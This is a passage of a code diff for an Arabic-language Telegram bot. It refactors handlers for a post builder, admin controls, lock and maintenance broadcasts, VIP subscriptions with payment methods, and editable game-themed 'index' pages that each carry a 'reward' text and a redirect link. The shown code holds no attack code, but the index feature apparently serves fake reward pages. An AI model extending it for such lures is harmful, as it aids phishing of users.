-        f"• المشتركون في النسخة المدفوعة VIP: <b>{vip_count}</b>"
-    )
-    bot.send_message(chat_id, text, parse_mode="HTML", reply_markup=build_admin_inline_keyboard(cfg))
+    bot.send_message(chat_id, f"⚙️ <b>لوحة التحكم</b>\n\n• زر تغيير صورة الإندكس: <b>{'ظاهر ✅' if cfg.get('show_index_logo_button', True) else 'مخفي 🙈'}</b>\n• المشتركون في النسخة المدفوعة VIP: <b>{len(list_vip_members())}</b>", parse_mode="HTML", reply_markup=build_admin_inline_keyboard(cfg))
 
 def check_user_access(m, is_callback=False):
-    if m.chat.id == YOUR_ID or BOT_MODE == "open":
-        return True
-    msg = (
-        "<b>⚠️ عذراً، البوت مغلق حالياً لأمر طارئ.</b>\n"
-        "<b>🔱 يمكنك طلب أو تفعيل النسخة VIP عبر الزر بالأسفل أو إرسال كلمة <code>اشتراك</code>.</b>"
-        if BOT_MODE == "locked" else
-        "<b>🚧 عذراً، البوت في وضع الصيانة حالياً.</b>\n"
-        "<b>🔱 يمكنك طلب أو تفعيل النسخة VIP عبر الزر بالأسفل أو إرسال كلمة <code>اشتراك</code>.</b>"
-    )
+    if m.chat.id == YOUR_ID or BOT_MODE == "open": return True
     if is_callback:
-        try:
-            bot.answer_callback_query(m.id, "⛔ البوت غير متاح حالياً. أرسل كلمة اشتراك.")
-        except Exception:
-            pass
+        try: bot.answer_callback_query(m.id, "⛔ البوت غير متاح حالياً. أرسل كلمة اشتراك.")
+        except Exception: pass
     else:
-        bot.send_message(m.chat.id, msg, parse_mode="HTML", reply_markup=build_locked_inline_keyboard())
+        lbl = "مغلق حالياً لأمر طارئ" if BOT_MODE == "locked" else "في وضع الصيانة حالياً"
+        bot.send_message(m.chat.id, f"<b>⚠️ عذراً، البوت {lbl}.</b>\n<b>🔱 يمكنك طلب أو تفعيل النسخة VIP عبر الزر بالأسفل أو إرسال كلمة <code>اشتراك</code>.</b>", parse_mode="HTML", reply_markup=build_locked_inline_keyboard())
     return False
 
-# ================= ردود منشئ المنشورات (Inline Callbacks) =================
 @bot.callback_query_handler(func=lambda call: call.data.startswith("pst_"))
 def callback_post_maker(call):
-    if not check_user_access(call.message, is_callback=True):
-        return
-    chat_id = call.message.chat.id
-    data = call.data
-
+    if not check_user_access(call.message, is_callback=True): return
+    chat_id, data = call.message.chat.id, call.data
     if data == "pst_list":
         bot.answer_callback_query(call.id, "📂 المنشورات المحفوظة")
         send_saved_posts_list(chat_id)
-        return
-
-    if data.startswith("pst_ch_"):
-        ch_key = data.replace("pst_ch_", "", 1)
-        if ch_key not in POST_CHANNELS:
-            return
-        state = POST_BUILDER_STATE.get(chat_id)
-        if not state:
-            state = {
-                "step": "await_photo",
-                "post": {
-                    "id": uuid.uuid4().hex[:8],
-                    "channel": ch_key,
-                    "channel_label": POST_CHANNELS[ch_key],
-                    "photo": "",
-                    "caption": "",
-                    "link": ""
-                },
-                "is_saved": False
-            }
-            POST_BUILDER_STATE[chat_id] = state
-        else:
-            state["post"]["channel"] = ch_key
-            state["post"]["channel_label"] = POST_CHANNELS[ch_key]
-            state["step"] = "await_photo"
-
-        bot.answer_callback_query(call.id, POST_CHANNELS[ch_key])
-        bot.send_message(
-            chat_id,
-            f"✅ تم اختيار: <b>{POST_CHANNELS[ch_key]}</b>\n\n"
-            f"2️⃣ أرسل الآن <b>الصورة</b> الخاصة بالمنشور (أو رابط صورة مباشر)، أو اضغط <b>⏭️ تخطي هذه الخطوة</b>:",
-            parse_mode="HTML",
-            reply_markup=build_post_step_reply_keyboard(allow_skip=True)
-        )
-        return
-
-    if data.startswith("pst_open_"):
+    elif data.startswith("pst_ch_"):
+        ch = data.replace("pst_ch_", "", 1)
+        if ch not in POST_CHANNELS: return
+        st = POST_BUILDER_STATE.get(chat_id) or {"step": "await_photo", "post": {"id": uuid.uuid4().hex[:8], "channel": ch, "channel_label": POST_CHANNELS[ch], "photo": "", "caption": "", "link": ""}, "is_saved": False}
+        st["post"].update({"channel": ch, "channel_label": POST_CHANNELS[ch]})
+        st["step"] = "await_photo"
+        POST_BUILDER_STATE[chat_id] = st
+        bot.answer_callback_query(call.id, POST_CHANNELS[ch])
+        bot.send_message(chat_id, f"✅ تم اختيار: <b>{POST_CHANNELS[ch]}</b>\n\n2️⃣ أرسل الآن <b>الصورة</b> الخاصة بالمنشور (أو رابط صورة مباشر)، أو اضغط <b>⏭️ تخطي هذه الخطوة</b>:", parse_mode="HTML", reply_markup=build_post_step_reply_keyboard(allow_skip=True))
+    elif data.startswith("pst_open_"):
         pid = data.replace("pst_open_", "", 1)
-        post_obj = find_user_post(chat_id, pid)
-        if not post_obj:
-            bot.answer_callback_query(call.id, "⚠️ المنشور غير موجود.")
-            return
-        POST_BUILDER_STATE[chat_id] = {"step": "ready", "post": copy.deepcopy(post_obj), "is_saved": True}
+        p = find_user_post(chat_id, pid)
+        if not p: bot.answer_callback_query(call.id, "⚠️ المنشور غير موجود."); return
+        POST_BUILDER_STATE[chat_id] = {"step": "ready", "post": copy.deepcopy(p), "is_saved": True}
         bot.answer_callback_query(call.id, "📄 تم الفتح")
-        send_post_preview(chat_id, post_obj, is_saved=True)
-        return
-
-    if data.startswith("pst_save_"):
+        send_post_preview(chat_id, p, is_saved=True)
+    elif data.startswith("pst_save_"):
         pid = data.replace("pst_save_", "", 1)
-        state = POST_BUILDER_STATE.get(chat_id)
-        post_obj = None
-        if state and state.get("post", {}).get("id") == pid:
-            post_obj = state["post"]
-        else:
-            post_obj = find_user_post(chat_id, pid)
-        if not post_obj:
-            bot.answer_callback_query(call.id, "⚠️ انتهت الجلسة، أعد فتح المنشور.")
-            return
-        is_vip = is_vip_user(chat_id, call.from_user.username if call.from_user else None)
-        existing_posts = get_user_posts(chat_id)
-        already_saved = any(p.get("id") == pid for p in existing_posts)
-        if not is_vip and not already_saved and len(existing_posts) >= FREE_SAVED_POSTS_LIMIT:
+        st = POST_BUILDER_STATE.get(chat_id)
+        p = st["post"] if (st and st.get("post", {}).get("id") == pid) else find_user_post(chat_id, pid)
+        if not p: bot.answer_callback_query(call.id, "⚠️ انتهت الجلسة، أعد فتح المنشور."); return
+        existing = get_user_posts(chat_id)
+        if not is_vip_user(chat_id, call.from_user.username if call.from_user else None) and not any(x.get("id") == pid for x in existing) and len(existing) >= FREE_SAVED_POSTS_LIMIT:
             bot.answer_callback_query(call.id, "🔒 يلزم اشتراك VIP")
             send_vip_locked_notice(chat_id, f"حفظ أكثر من {FREE_SAVED_POSTS_LIMIT} منشورات")
             return
-        saved_obj = save_user_post_item(chat_id, post_obj)
-        POST_BUILDER_STATE[chat_id] = {"step": "ready", "post": copy.deepcopy(saved_obj), "is_saved": True}
+        saved = save_user_post_item(chat_id, p)
+        POST_BUILDER_STATE[chat_id] = {"step": "ready", "post": copy.deepcopy(saved), "is_saved": True}
         bot.answer_callback_query(call.id, "💾 تم حفظ المنشور بنجاح!")
-        send_post_preview(chat_id, saved_obj, is_saved=True, header_note="💾 <b>تم حفظ المنشور ويمكنك الرجوع إليه في أي وقت!</b>")
-        return
-
-    if data.startswith("pst_del_"):
+        send_post_preview(chat_id, saved, is_saved=True, header_note="💾 <b>تم حفظ المنشور ويمكنك الرجوع إليه في أي وقت!</b>")
+    elif data.startswith("pst_del_"):
         pid = data.replace("pst_del_", "", 1)
         deleted = delete_user_post(chat_id, pid)
-        state = POST_BUILDER_STATE.get(chat_id)
-        if state and state.get("post", {}).get("id") == pid:
-            POST_BUILDER_STATE.pop(chat_id, None)
+        if POST_BUILDER_STATE.get(chat_id, {}).get("post", {}).get("id") == pid: POST_BUILDER_STATE.pop(chat_id, None)
         bot.answer_callback_query(call.id, "🗑️ تم الحذف" if deleted else "⚠️ غير موجود")
         bot.send_message(chat_id, "🗑️ تم حذف المنشور من المحفوظات.", reply_markup=build_post_maker_reply_keyboard())
-        return
-
-    if data.startswith("pst_export_"):
+    elif data.startswith("pst_export_"):
         pid = data.replace("pst_export_", "", 1)
-        state = POST_BUILDER_STATE.get(chat_id)
-        post_obj = state["post"] if (state and state.get("post", {}).get("id") == pid) else find_user_post(chat_id, pid)
-        if not post_obj:
-            bot.answer_callback_query(call.id, "⚠️ المنشور غير موجود.")
-            return
+        st = POST_BUILDER_STATE.get(chat_id)
+        p = st["post"] if (st and st.get("post", {}).get("id") == pid) else find_user_post(chat_id, pid)
+        if not p: bot.answer_callback_query(call.id, "⚠️ المنشور غير موجود."); return
         bot.answer_callback_query(call.id, "📋 جاهز للنسخ")
-        merged_plain = escape_html_text(format_merged_post_body(post_obj))
-        photo_ref = (post_obj.get("photo") or "").strip()
-        if photo_ref:
-            try:
-                bot.send_photo(chat_id, photo=photo_ref, caption=merged_plain[:1020], parse_mode="HTML")
-                return
-            except Exception:
-                pass
-        bot.send_message(chat_id, merged_plain, parse_mode="HTML")
-        return
-
-    if data.startswith(("pst_edit_txt_", "pst_edit_img_", "pst_edit_lnk_")):
-        if data.startswith("pst_edit_txt_"):
-            field, pid, prompt_msg = "edit_caption", data.replace("pst_edit_txt_", "", 1), "✏️ أرسل <b>النص الجديد</b> للمنشور:"
-        elif data.startswith("pst_edit_img_"):
-            field, pid, prompt_msg = "edit_photo", data.replace("pst_edit_img_", "", 1), "🖼️ أرسل <b>الصورة الجديدة</b> (أو رابط صورة):"
+        plain, pref = escape_html_text(format_merged_post_body(p)), (p.get("photo") or "").strip()
+        if pref:
+            try: bot.send_photo(chat_id, photo=pref, caption=plain[:1020], parse_mode="HTML"); return
+            except Exception: pass
+        bot.send_message(chat_id, plain, parse_mode="HTML")
+    elif data.startswith(("pst_edit_txt_", "pst_edit_img_", "pst_edit_lnk_")):
+        if data.startswith("pst_edit_txt_"): fld, pid, prm = "edit_caption", data.replace("pst_edit_txt_", "", 1), "✏️ أرسل <b>النص الجديد</b> للمنشور:"
+        elif data.startswith("pst_edit_img_"): fld, pid, prm = "edit_photo", data.replace("pst_edit_img_", "", 1), "🖼️ أرسل <b>الصورة الجديدة</b> (أو رابط صورة):"
+        else: fld, pid, prm = "edit_link", data.replace("pst_edit_lnk_", "", 1), "🔗 أرسل <b>الرابط الجديد</b> للمنشور:"
+        st = POST_BUILDER_STATE.get(chat_id)
+        if st and st.get("post", {}).get("id") == pid: pobj, is_s = st["post"], st.get("is_saved", False)
         else:
-            field, pid, prompt_msg = "edit_link", data.replace("pst_edit_lnk_", "", 1), "🔗 أرسل <b>الرابط الجديد</b> للمنشور:"
-
-        state = POST_BUILDER_STATE.get(chat_id)
-        if state and state.get("post", {}).get("id") == pid:
-            post_obj = state["post"]
-            is_saved = state.get("is_saved", False)
-        else:
-            found = find_user_post(chat_id, pid)
-            if not found:
-                bot.answer_callback_query(call.id, "⚠️ افتح المنشور من المحفوظات أولاً.")
-                return
-            post_obj = copy.deepcopy(found)
-            is_saved = True
-
-        POST_BUILDER_STATE[chat_id] = {"step": field, "post": post_obj, "is_saved": is_saved}
+            fnd = find_user_post(chat_id, pid)
+            if not fnd: bot.answer_callback_query(call.id, "⚠️ افتح المنشور من المحفوظات أولاً."); return
+            pobj, is_s = copy.deepcopy(fnd), True
+        POST_BUILDER_STATE[chat_id] = {"step": fld, "post": pobj, "is_saved": is_s}
         bot.answer_callback_query(call.id, "✏️ وضع التعديل")
-        bot.send_message(chat_id, prompt_msg, parse_mode="HTML", reply_markup=build_post_step_reply_keyboard(allow_skip=False))
-        return
+        bot.send_message(chat_id, prm, parse_mode="HTML", reply_markup=build_post_step_reply_keyboard(allow_skip=False))
 
-# ================= لوحة التحكم =================
 @bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() in ["لوحة التحكم", "التحكم", MAIN_ADMIN_BTN] and m.from_user and m.from_user.id == YOUR_ID)
 def control_panel(m):
-    PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-    POST_BUILDER_STATE.pop(m.chat.id, None)
+    for d in (PENDING_ADMIN_EDIT, POST_BUILDER_STATE): d.pop(m.chat.id, None)
     AWAITING_SHORTEN_INPUT.discard(m.chat.id)
     bot.send_message(m.chat.id, "⚙️ <b>لوحة التحكم</b>", parse_mode="HTML", reply_markup=build_admin_reply_keyboard())
     send_admin_panel(m.chat.id)
 
 @bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() == "📊 الإحصائيات" and m.from_user and m.from_user.id == YOUR_ID)
 def show_stats(m):
-    count = len(get_recipient_ids())
-    vip_count = len(list_vip_members())
-    bot.send_message(
-        m.chat.id,
-        f"📊 <b>إحصائيات البوت:</b>\n\n👥 عدد المستخدمين المسجلين: <b>{count}</b>\n🔱 مشتركو النسخة المدفوعة VIP: <b>{vip_count}</b>",
-        parse_mode="HTML"
-    )
+    bot.send_message(m.chat.id, f"📊 <b>إحصائيات البوت:</b>\n\n👥 عدد المستخدمين المسجلين: <b>{len(get_recipient_ids())}</b>\n🔱 مشتركو النسخة المدفوعة VIP: <b>{len(list_vip_members())}</b>", parse_mode="HTML")
 
 @bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() == "📢 إشعار جماعي" and m.from_user and m.from_user.id == YOUR_ID)
 def prompt_custom_broadcast(m):
@@ -1095,289 +881,162 @@ def prompt_custom_broadcast(m):
 def lock_bot(m):
     set_bot_mode("locked")
     bot.send_message(m.chat.id, "🔒 تم قفل البوت. جاري نشر إشعار الغلق الطارئ للمستخدمين...")
-    alert_text = (
-        "🚨 <b>تنبيه هام // إغلاق طارئ</b>\n\n"
-        "🔒 تم غلق البوت مؤقتاً لأمر طارئ.\n"
-        "نعتذر عن الإزعاج، وسيتم إعلامكم فور عودة الخدمة."
-    )
-    start_broadcast_async(m.chat.id, alert_text, "🔒 <b>إشعار غلق البوت لأمر طارئ</b>", job_key="mode_change")
+    start_broadcast_async(m.chat.id, "🚨 <b>تنبيه هام // إغلاق طارئ</b>\n\n🔒 تم غلق البوت مؤقتاً لأمر طارئ.\nنعتذر عن الإزعاج، وسيتم إعلامكم فور عودة الخدمة.", "🔒 <b>إشعار غلق البوت لأمر طارئ</b>", job_key="mode_change")
 
 @bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() == "🚧 وضع الصيانة" and m.from_user and m.from_user.id == YOUR_ID)
 def maintenance_bot(m):
     set_bot_mode("maintenance")
     bot.send_message(m.chat.id, "🚧 تم تفعيل وضع الصيانة. جاري نشر إشعار الصيانة للمستخدمين...")
-    alert_text = (
-        "🚧 <b>تنبيه صيانة</b>\n\n"
-        "البوت متوقف مؤقتاً لإجراء صيانة طارئة وتحسين الأداء.\n"
-        "نشكركم على صبركم."
-    )
-    start_broadcast_async(m.chat.id, alert_text, "🚧 <b>إشعار وضع الصيانة</b>", job_key="mode_change")
+    start_broadcast_async(m.chat.id, "🚧 <b>تنبيه صيانة</b>\n\nالبوت متوقف مؤقتاً لإجراء صيانة طارئة وتحسين الأداء.\nنشكركم على صبركم.", "🚧 <b>إشعار وضع الصيانة</b>", job_key="mode_change")
 
 @bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() == "🔓 فتح البوت" and m.from_user and m.from_user.id == YOUR_ID)
 def unlock_bot(m):
     set_bot_mode("open")
     bot.send_message(m.chat.id, "🔓 تم فتح البوت. جاري نشر إشعار عودة البوت للمستخدمين...")
-    alert_text = (
-        "🔓 <b>تم فتح البوت من جديد</b>\n\n"
-        "عادت الخدمات للعمل بشكل طبيعي، يمكنك الآن استخدام البوت مجدداً."
-    )
-    start_broadcast_async(m.chat.id, alert_text, "🔓 <b>إشعار فتح البوت</b>", job_key="mode_change")
+    start_broadcast_async(m.chat.id, "🔓 <b>تم فتح البوت من جديد</b>\n\nعادت الخدمات للعمل بشكل طبيعي، يمكنك الآن استخدام البوت مجدداً.", "🔓 <b>إشعار فتح البوت</b>", job_key="mode_change")
 
-# ================= أوامر التعديل من داخل البوت (للأدمن فقط) =================
 @bot.callback_query_handler(func=lambda call: call.data.startswith("adm_"))
 def callback_admin_actions(call):
-    if call.from_user.id != YOUR_ID:
-        bot.answer_callback_query(call.id, "⛔ هذا القسم مخصص للإدارة فقط.")
-        return
-    chat_id, cfg, platforms, indexes = call.message.chat.id, *get_runtime_data()[:3]
+    if call.from_user.id != YOUR_ID: bot.answer_callback_query(call.id, "⛔ هذا القسم مخصص للإدارة فقط."); return
+    chat_id, (cfg, platforms, indexes, _) = call.message.chat.id, get_runtime_data()
     data = call.data
-
     if data == "adm_back":
         PENDING_ADMIN_EDIT.pop(chat_id, None)
         bot.answer_callback_query(call.id, "↩️ العودة")
         bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text="⚙️ <b>لوحة التحكم</b>\n\nاختر القسم لتعديله 👇", parse_mode="HTML", reply_markup=build_admin_inline_keyboard(cfg))
-        return
-
-    if data == "adm_vip_pay_menu":
+    elif data.startswith("adm_vdur_"):
+        rest = data.replace("adm_vdur_", "", 1)
+        idx_str, enc_id = rest.split("_", 1)
+        try:
+            preset_idx = int(idx_str)
+            identifier = base64.urlsafe_b64decode(enc_id.encode("ascii")).decode("utf-8")
+            _, dur_sec, dur_lbl = VIP_DURATION_PRESETS[preset_idx]
+        except Exception:
+            bot.answer_callback_query(call.id, "⚠️ خطأ في المدة.")
+            return
+        PENDING_ADMIN_EDIT.pop(chat_id, None)
+        bot.answer_callback_query(call.id, f"✅ {dur_lbl}")
+        finalize_vip_grant_message(chat_id, identifier, dur_sec, dur_lbl)
+    elif data == "adm_vip_pay_menu":
         bot.answer_callback_query(call.id, "💳 تعديل وسائل الدفع")
-        pay_methods = cfg.get("vip_payment_methods") or DEFAULT_VIP_PAYMENT_METHODS
-        kb = InlineKeyboardMarkup(row_width=2)
-        kb.add(
+        pm = cfg.get("vip_payment_methods") or DEFAULT_VIP_PAYMENT_METHODS
+        kb = InlineKeyboardMarkup(row_width=2).add(
             InlineKeyboardButton(VIP_PAY_BTN_PAYPAL, callback_data="adm_edit_pay_paypal"),
             InlineKeyboardButton(VIP_PAY_BTN_REDOTPAY, callback_data="adm_edit_pay_redotpay"),
             InlineKeyboardButton(VIP_PAY_BTN_BARIDIMOB, callback_data="adm_edit_pay_baridimob"),
             InlineKeyboardButton(VIP_PAY_BTN_FLEXI, callback_data="adm_edit_pay_flexi")
-        )
-        kb.add(InlineKeyboardButton("↩️ رجوع", callback_data="adm_back"))
-        summary_lines = [
-            f"• {m.get('label', k)}: <code>{escape_html_text(m.get('details', ''))}</code>"
-            for k, m in pay_methods.items()
-        ]
-        bot.edit_message_text(
-            chat_id=chat_id,
-            message_id=call.message.message_id,
-            text=(
-                "💳 <b>تعديل وسائل الدفع للنسخة VIP</b>\n\n"
-                "اختر وسيلة الدفع لتعديل تفاصيلها/رسالتها التي تظهر للمستخدم عند الضغط عليها:\n\n"
-                + "\n".join(summary_lines)
-            ),
-            parse_mode="HTML",
-            reply_markup=kb
-        )
-        return
-
-    if data.startswith("adm_edit_pay_"):
-        pay_key = data.replace("adm_edit_pay_", "", 1)
-        pay_methods = cfg.get("vip_payment_methods") or DEFAULT_VIP_PAYMENT_METHODS
-        if pay_key in pay_methods:
-            PENDING_ADMIN_EDIT[chat_id] = {"action": "vip_pay_details", "target": pay_key}
+        ).add(InlineKeyboardButton("↩️ رجوع", callback_data="adm_back"))
+        lines = [f"• {v.get('label', k)}: <code>{escape_html_text(v.get('details', ''))}</code>" for k, v in pm.items()]
+        bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text="💳 <b>تعديل وسائل الدفع للنسخة VIP</b>\n\nاختر وسيلة الدفع لتعديل تفاصيلها/رسالتها التي تظهر للمستخدم عند الضغط عليها:\n\n" + "\n".join(lines), parse_mode="HTML", reply_markup=kb)
+    elif data.startswith("adm_edit_pay_"):
+        pk, pm = data.replace("adm_edit_pay_", "", 1), cfg.get("vip_payment_methods") or DEFAULT_VIP_PAYMENT_METHODS
+        if pk in pm:
+            PENDING_ADMIN_EDIT[chat_id] = {"action": "vip_pay_details", "target": pk}
             bot.answer_callback_query(call.id, "✏️ جاهز")
-            current_txt = pay_methods[pay_key].get("details", "")
-            bot.send_message(
-                chat_id,
-                f"✏️ <b>تعديل {pay_methods[pay_key].get('label', pay_key)}</b>\n\n"
-                f"النص الحالي:\n<code>{escape_html_text(current_txt)}</code>\n\n"
-                f"أرسل الآن النص/البيانات الجديدة لهذه الوسيلة:",
-                parse_mode="HTML"
-            )
-        return
-
-    if data == "adm_vip_menu":
+            bot.send_message(chat_id, f"✏️ <b>تعديل {pm[pk].get('label', pk)}</b>\n\nالنص الحالي:\n<code>{escape_html_text(pm[pk].get('details', ''))}</code>\n\nأرسل الآن النص/البيانات الجديدة لهذه الوسيلة:", parse_mode="HTML")
+    elif data == "adm_vip_menu":
         bot.answer_callback_query(call.id, "🔱 إدارة VIP")
-        kb = InlineKeyboardMarkup(row_width=1)
-        kb.add(
-            InlineKeyboardButton("➕ فتح صلاحيات VIP (بالآيدي أو اليوزر)", callback_data="adm_vip_grant"),
+        kb = InlineKeyboardMarkup(row_width=1).add(
+            InlineKeyboardButton("➕ فتح صلاحيات VIP (بالآيدي + مدة)", callback_data="adm_vip_grant"),
             InlineKeyboardButton("➖ سحب صلاحيات VIP (بالآيدي أو اليوزر)", callback_data="adm_vip_revoke"),
             InlineKeyboardButton("📋 عرض قائمة المشتركين VIP", callback_data="adm_vip_list"),
             InlineKeyboardButton("↩️ رجوع", callback_data="adm_back")
         )
-        bot.edit_message_text(
-            chat_id=chat_id,
-            message_id=call.message.message_id,
-            text="🔱 <b>إدارة صلاحيات النسخة المدفوعة VIP</b>\n\nيمكنك منح أو سحب الصلاحيات باستخدام <b>الآيدي (ID)</b> أو <b>اليوزر (@username)</b>:",
-            parse_mode="HTML",
-            reply_markup=kb
-        )
-        return
-
-    if data == "adm_vip_grant":
-        PENDING_ADMIN_EDIT[chat_id] = {"action": "vip_grant"}
-        bot.answer_callback_query(call.id, "➕ جاهز")
-        bot.send_message(
-            chat_id,
-            "➕ <b>فتح صلاحيات النسخة المدفوعة VIP</b>\n\nأرسل <b>الآيدي (ID)</b> أو <b>اليوزر (@username)</b> للشخص الذي تريد تفعيل الصلاحيات له:",
-            parse_mode="HTML"
-        )
-        return
-
-    if data == "adm_vip_revoke":
-        PENDING_ADMIN_EDIT[chat_id] = {"action": "vip_revoke"}
-        bot.answer_callback_query(call.id, "➖ جاهز")
-        bot.send_message(
-            chat_id,
-            "➖ <b>سحب صلاحيات النسخة المدفوعة VIP</b>\n\nأرسل <b>الآيدي (ID)</b> أو <b>اليوزر (@username)</b> للشخص الذي تريد سحب الصلاحيات منه:",
-            parse_mode="HTML"
-        )
-        return
-
-    if data == "adm_vip_list":
+        bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text="🔱 <b>إدارة صلاحيات النسخة المدفوعة VIP</b>\n\nيمكنك التفعيل <b>بالوقت</b> (ساعة، ساعتين، يوم، يومين، أسبوع، شهر، أو دائم) باستخدام <b>الآيدي (ID)</b> أو <b>اليوزر (@username)</b>:", parse_mode="HTML", reply_markup=kb)
+    elif data in {"adm_vip_grant", "adm_vip_revoke"}:
+        act = "vip_grant" if data.endswith("grant") else "vip_revoke"
+        PENDING_ADMIN_EDIT[chat_id] = {"action": act}
+        bot.answer_callback_query(call.id, "➕ جاهز" if act == "vip_grant" else "➖ جاهز")
+        if act == "vip_grant":
+            bot.send_message(
+                chat_id,
+                "➕ <b>تفعيل صلاحيات النسخة VIP بالآيدي والوقت</b>\n\n"
+                "أرسل <b>الآيدي (أو اليوزر) + المدة</b>، أو أرسل الآيدي فقط لاختيار المدة من الأزرار:\n"
+                "• <code>123456789 1h</code> (ساعة)\n"
+                "• <code>123456789 2h</code> (ساعتين)\n"
+                "• <code>123456789 1d</code> (يوم)\n"
+                "• <code>123456789 2d</code> (يومين)\n"
+                "• <code>123456789 1w</code> (أسبوع)\n"
+                "• <code>123456789 1m</code> (شهر)\n"
+                "• أو بالعربية: <code>123456789 ساعتين</code> / <code>123456789 يومين</code>",
+                parse_mode="HTML"
+            )
+        else:
+            bot.send_message(chat_id, "➖ <b>سحب صلاحيات النسخة المدفوعة VIP</b>\n\nأرسل <b>الآيدي (ID)</b> أو <b>اليوزر (@username)</b> للشخص:", parse_mode="HTML")
+    elif data == "adm_vip_list":
         bot.answer_callback_query(call.id, "📋 القائمة")
-        members = list_vip_members()
-        body = "\n".join(members) if members else "لا يوجد مشتركو VIP مفعّلون حالياً."
-        bot.send_message(chat_id, f"📋 <b>قائمة المشتركين في النسخة المدفوعة VIP ({len(members)}):</b>\n\n{body}", parse_mode="HTML")
-        return
-
-    if data == "adm_set_welcome_photo":
+        mbs = list_vip_members()
+        bot.send_message(chat_id, f"📋 <b>قائمة المشتركين في النسخة المدفوعة VIP ({len(mbs)}):</b>\n\n" + ("\n".join(mbs) if mbs else "لا يوجد مشتركو VIP مفعّلون حالياً."), parse_mode="HTML")
+    elif data == "adm_set_welcome_photo":
         PENDING_ADMIN_EDIT[chat_id] = {"action": "welcome_photo"}
         bot.answer_callback_query(call.id, "🖼️ جاهز")
         bot.send_message(chat_id, "🖼️ أرسل الصورة أو رابطها.", parse_mode="HTML")
-        return
-
-    if data == "adm_set_welcome_text":
+    elif data == "adm_set_welcome_text":
         PENDING_ADMIN_EDIT[chat_id] = {"action": "welcome_text"}
         bot.answer_callback_query(call.id, "✍️ جاهز")
         bot.send_message(chat_id, "✍️ أرسل النص الجديد.", parse_mode="HTML")
-        return
-
-    if data == "adm_toggle_logo_btn":
+    elif data == "adm_toggle_logo_btn":
         cfg["show_index_logo_button"] = not cfg.get("show_index_logo_button", True)
         save_bot_config(cfg)
         bot.answer_callback_query(call.id, "تم التبديل ✅")
         bot.edit_message_reply_markup(chat_id=chat_id, message_id=call.message.message_id, reply_markup=build_admin_inline_keyboard(cfg))
-        return
-
-    if data == "adm_reset_default":
+    elif data == "adm_reset_default":
         set_bot_mode("open")
         save_bot_config(build_default_config())
         PENDING_ADMIN_EDIT.pop(chat_id, None)
         bot.answer_callback_query(call.id, "🔄 تمت الاستعادة")
         bot.send_message(chat_id, "🔄 تم استعادة الإعدادات.")
-        return
-
-    if data == "adm_menu_indexes":
+    elif data == "adm_menu_indexes":
         bot.answer_callback_query(call.id, "🎮 اختر")
-        kb = InlineKeyboardMarkup(row_width=2)
-        buttons = [InlineKeyboardButton(f"{info['emoji']} {info['short_name']}", callback_data=f"adm_pick_idx_{key}") for key, info in indexes.items()]
-        for i in range(0, len(buttons), 2):
-            kb.row(*buttons[i:i + 2])
-        kb.add(InlineKeyboardButton("↩️ رجوع", callback_data="adm_back"))
-        bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text="🎮 <b>اختر الإندكس:</b>", parse_mode="HTML", reply_markup=kb)
-        return
-
-    if data.startswith("adm_pick_idx_"):
-        idx_key = data.replace("adm_pick_idx_", "")
-        info = indexes.get(idx_key)
-        if not info:
-            return
+        kb, btns = InlineKeyboardMarkup(row_width=2), [InlineKeyboardButton(f"{info['emoji']} {info['short_name']}", callback_data=f"adm_pick_idx_{k}") for k, info in indexes.items()]
+        for i in range(0, len(btns), 2): kb.row(*btns[i:i + 2])
+        bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text="🎮 <b>اختر الإندكس:</b>", parse_mode="HTML", reply_markup=kb.add(InlineKeyboardButton("↩️ رجوع", callback_data="adm_back")))
+    elif data.startswith("adm_pick_idx_"):
+        ik, info = data.replace("adm_pick_idx_", ""), indexes.get(data.replace("adm_pick_idx_", ""))
+        if not info: return
         bot.answer_callback_query(call.id, "تعديل")
-        kb = InlineKeyboardMarkup(row_width=1)
-        kb.add(
-            InlineKeyboardButton("🖼️ تغيير الصورة", callback_data=f"adm_idx_logo_{idx_key}"),
-            InlineKeyboardButton("🎁 تغيير المكافأة", callback_data=f"adm_idx_reward_{idx_key}"),
-            InlineKeyboardButton("🔗 رابط التوجيه", callback_data=f"adm_idx_url_{idx_key}"),
-            InlineKeyboardButton("↩️ رجوع", callback_data="adm_menu_indexes")
-        )
+        kb = InlineKeyboardMarkup(row_width=1).add(InlineKeyboardButton("🖼️ تغيير الصورة", callback_data=f"adm_idx_logo_{ik}"), InlineKeyboardButton("🎁 تغيير المكافأة", callback_data=f"adm_idx_reward_{ik}"), InlineKeyboardButton("🔗 رابط التوجيه", callback_data=f"adm_idx_url_{ik}"), InlineKeyboardButton("↩️ رجوع", callback_data="adm_menu_indexes"))
         bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text=f"{info['emoji']} <b>إعدادات {info['name']}</b>", parse_mode="HTML", reply_markup=kb)
-        return
-
-    if data.startswith("adm_idx_logo_"):
-        idx_key = data.replace("adm_idx_logo_", "")
-        if idx_key in indexes:
-            PENDING_ADMIN_EDIT[chat_id] = {"action": "index_logo", "target": idx_key}
-            bot.answer_callback_query(call.id, "✅ جاهز")
-            bot.send_message(chat_id, "🖼️ أرسل الصورة أو رابطها.")
-        return
-
-    if data.startswith("adm_idx_reward_"):
-        idx_key = data.replace("adm_idx_reward_", "")
-        if idx_key in indexes:
-            PENDING_ADMIN_EDIT[chat_id] = {"action": "index_reward", "target": idx_key}
-            bot.answer_callback_query(call.id, "🎁 جاهز")
-            bot.send_message(chat_id, "🎁 أرسل النص الجديد.")
-        return
-
-    if data.startswith("adm_idx_url_"):
-        idx_key = data.replace("adm_idx_url_", "")
-        if idx_key in indexes:
-            PENDING_ADMIN_EDIT[chat_id] = {"action": "index_url", "target": idx_key}
-            bot.answer_callback_query(call.id, "🔗 جاهز")
-            bot.send_message(chat_id, "🔗 أرسل الرابط الجديد.")
-        return
-
-    if data == "adm_menu_platforms":
+    elif data.startswith(("adm_idx_logo_", "adm_idx_reward_", "adm_idx_url_")):
